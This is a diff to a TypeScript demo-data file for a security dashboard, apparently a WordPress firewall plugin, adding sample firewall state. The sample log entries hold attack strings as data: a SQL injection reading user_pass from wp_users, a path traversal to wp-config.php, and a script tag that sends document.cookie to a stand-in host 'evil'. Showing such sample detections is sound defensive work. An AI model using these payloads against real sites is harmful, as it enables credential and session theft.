@@ -1,4 +1,4 @@
-import type { SecurityActivity, SecurityBlocking, SecurityFleet, SecurityScans } from './types'
+import type { SecurityActivity, SecurityBlocking, SecurityFirewall, SecurityFleet, SecurityScans } from './types'
 
 /* Demo data for the activity log, the scans and the blocking settings: fixed values (documentation addresses
    203.0.113.0/24, 198.51.100.0/24 and 2001:db8::/32 only), the same on every render and in tests. */
@@ -66,5 +66,25 @@ export function demoSecurityFleet(): SecurityFleet {
       { name: 'Example Shop (new)', url: 'https://shop.example.net', adminUrl: '', reachable: true, error: '', checkedAt: '2026-11-30T09:00:00Z', version: '1.6.1', tone: 'off', integrityOpen: 0, healthOpen: 0, week: { refusals: 0, failedSignIns: 0, spam: 0, bans: 0, blocked: 0 }, scans: [] },
       { name: 'Example Events', url: 'https://events.example.com', adminUrl: '#', reachable: false, error: 'The key was refused (HTTP 403).', checkedAt: null, version: '', tone: 'off', integrityOpen: 0, healthOpen: 0, week: { refusals: 0, failedSignIns: 0, spam: 0, bans: 0, blocked: 0 }, scans: [] },
     ],
+  }
+}
+
+export function demoSecurityFirewall({ mode = 'learn' }: { mode?: 'off' | 'learn' | 'block' } = {}): SecurityFirewall {
+  return {
+    mode,
+    learnUntil: mode === 'learn' ? '2026-12-07T09:00:00Z' : null,
+    early: mode !== 'off',
+    blockedToday: mode === 'block' ? 31 : 0,
+    learnedToday: mode === 'learn' ? 12 : 0,
+    rate: { all: 240, notfound: 60, action: 'throttle' },
+    challenge: true,
+    fastCounter: mode !== 'off',
+    limitedToday: 4,
+    hits: [
+      { at: '2026-11-30T08:41:12Z', outcome: mode === 'block' ? 'blocked' : 'learned', rules: 'sqli-union', method: 'GET', path: '/shop/', param: 'orderby', excerpt: "price' union select user_pass from wp_users-- -", ip: '198.51.100.23', country: 'NL', ref: '7f3a91c2' },
+      { at: '2026-11-30T07:02:55Z', outcome: mode === 'block' ? 'blocked' : 'learned', rules: 'lfi-sensitive', method: 'GET', path: '/', param: 'file', excerpt: '../../../wp-config.php', ip: '203.0.113.77', country: 'US', ref: '0b44d1e9' },
+      { at: '2026-11-29T22:15:03Z', outcome: mode === 'block' ? 'blocked' : 'learned', rules: 'xss-script', method: 'POST', path: '/wp-json/forms/v1/submit', param: 'message', excerpt: '<script>fetch("//evil/?c="+document.cookie)</script>', ip: '2001:db8::99', country: 'DE', ref: 'c912ee01' },
+    ],
+    allow: mode === 'block' ? [{ rule: 'xss-tags', param: 'svg_icon', path: '/wp-json/builder/v1/' }] : [],
   }
 }
